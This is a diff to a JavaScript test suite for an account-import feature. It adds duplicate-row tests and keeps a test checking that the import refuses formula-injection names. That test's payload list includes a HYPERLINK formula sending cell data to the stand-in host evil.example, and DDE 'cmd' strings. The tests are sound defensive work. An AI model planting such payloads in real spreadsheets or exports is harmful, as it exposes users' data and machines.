@@ -17,7 +17,52 @@ export async function phase6(base, dbPath, S) {
   await h3Formulas(t, base, dbPath, S, rw);
   await h4Lengths(t, base, dbPath, S, rw);
   await h5Dates(t, base, dbPath, S, rw);
+  await mediumDuplicates(t, base, dbPath, S, rw);
   return t.save();
+}
+
+// ---------------------------------------------------------------- Medium: duplicate rows in one import
+async function mediumDuplicates(t, base, dbPath, S, rw) {
+  const A = "Duplicates";
+  const admin = await Client.login(base, S.victim.emails.admin);
+  const tid = S.victim.tenantId;
+  const acct = (n) => q(dbPath, "SELECT name, renewal_date d FROM accounts WHERE tenant_id = ? AND name = ? COLLATE NOCASE", tid, n);
+  let r = await admin.action("importAccountsAction", [{ fileName: "dups.csv", blankClears: false, rows: [
+    { name: "Dup Cedar", renewal: "2027-01-10", metrics: {} }, { name: "Dup Unique", metrics: {} }, { name: "  dup   CEDAR ", renewal: "2027-09-30", metrics: {} },
+  ] }]);
+  const errs = r.result?.errors ?? [];
+  t.check(A, "two rows for the same account (any case or spacing) are not merged: both are skipped with a 'duplicate' message", acct("Dup Cedar").length === 0 && errs.filter((e) => /duplicate Account Name, also on row/.test(e)).length === 2 && r.result?.created === 1, errs.join(" | "));
+  t.check(A, "the message names the other row so the user can find it", errs.some((e) => /^Row 2 .*also on row 4/.test(e)) && errs.some((e) => /^Row 4 .*also on row 2/.test(e)), errs.join(" | "));
+  r = await admin.action("importAccountsAction", [{ fileName: "dups.csv", blankClears: false, rows: [{ name: "Dup Cedar", line: 4, renewal: "2027-09-30", metrics: {} }] }]);
+  t.check(A, "after the user picks a row, only that row is imported", acct("Dup Cedar")[0]?.d === "2027-09-30", JSON.stringify(acct("Dup Cedar")));
+
+  try {
+    const { chromium } = createRequire(path.join(APP, "package.json"))("playwright");
+    const L = await import("./lib.mjs");
+    const fsm = (await import("node:fs")).default;
+    const browser = await chromium.launch();
+    const ctx = await browser.newContext({ timezoneId: "Asia/Kolkata" });
+    await ctx.addCookies([{ name: "retentia_session", value: /retentia_session=([0-9a-f]+)/.exec(admin.cookie)[1], url: base }]);
+    const p = await ctx.newPage();
+    fsm.mkdirSync(L.WORK, { recursive: true });
+    const cf = path.join(L.WORK, "dups.csv");
+    fsm.writeFileSync(cf, "Account Name,Renewal Date\nDup Birch,2027-01-10\nDup Maple,2027-05-05\ndup birch ,2027-09-30\n");
+    await p.goto(base + "/w/admin/import");
+    await p.setInputFiles('input[type="file"]', cf);
+    await p.getByTestId("duplicates").waitFor({ timeout: 10000 });
+    const panel = await p.getByTestId("duplicates").innerText();
+    const btn = p.getByRole("button", { name: /^Import \d+ row/ });
+    const blocked = await btn.isDisabled();
+    t.check(A, "the import preview lists the duplicate rows side by side with their values", /1 account name\(s\) appear more than once/.test(panel) && /Row 2/.test(panel) && /Row 4/.test(panel) && /2027-09-30/.test(panel), panel.replace(/\s+/g, " ").slice(0, 200));
+    t.check(A, "import is blocked until a row is chosen for every duplicated name", blocked);
+    await p.getByLabel("Keep row 4 for Dup Birch").check();
+    const label = await btn.innerText();
+    await btn.click();
+    await p.getByText(/Import complete/).waitFor({ timeout: 30000 });
+    t.check(A, "the chosen row (row 4) is imported, the other is left out, nothing else changes", label === "Import 2 row(s)" && acct("Dup Birch").length === 1 && acct("Dup Birch")[0].d === "2027-09-30" && acct("Dup Maple").length === 1, `${label}; Birch ${acct("Dup Birch")[0]?.d}`);
+    await browser.close();
+  } catch (e) { t.check(A, "browser duplicate tests ran", false, e.message.slice(0, 200)); }
+  rw((d) => d.prepare("DELETE FROM accounts WHERE tenant_id = ? AND name LIKE 'Dup %'").run(tid));
 }
 
 // ---------------------------------------------------------------- H5 + Medium: renewal dates in India time
@@ -140,7 +185,7 @@ async function h3Formulas(t, base, dbPath, S, rw) {
   const A = "H3 formulas";
   const admin = await Client.login(base, S.victim.emails.admin);
   const tid = S.victim.tenantId;
-  const payloads = ["=HYPERLINK(\"http://evil.example/?x=\"&A1,\"Open\")", "+1+cmd|' /C calc'!A0", "-2+3+cmd|' /C calc'!A0", "@SUM(1+1)", "\t=1+1", "=1+1"];
+  const payloads = ["=HYPERLINK(\"http://evil.example/?x=\"&A1,\"Open\")", "+1+cmd|' /C calc'!A0", "-2+3+cmd|' /C calc'!A0", "@SUM(1+1)", "\t=2+2", "=1+1"];
   let r = await admin.action("importAccountsAction", [{ fileName: "h3.csv", blankClears: false, rows: [...payloads.map((p) => ({ name: p, metrics: {} })), { name: "H3 Plus + Partners", metrics: {} }, { name: "H3 Child Co", parentName: null, childSegment: "=1+2", metrics: {} }] }]);
   const errs = r.result?.errors ?? [];
   t.check(A, "import refuses every account name that starts like a formula, with a clear reason per row", r.result?.created === 1 && errs.filter((e) => /spreadsheet apps would run it as a formula/.test(e)).length === payloads.length + 1, `${r.result?.created} created; ${errs[0]}`);
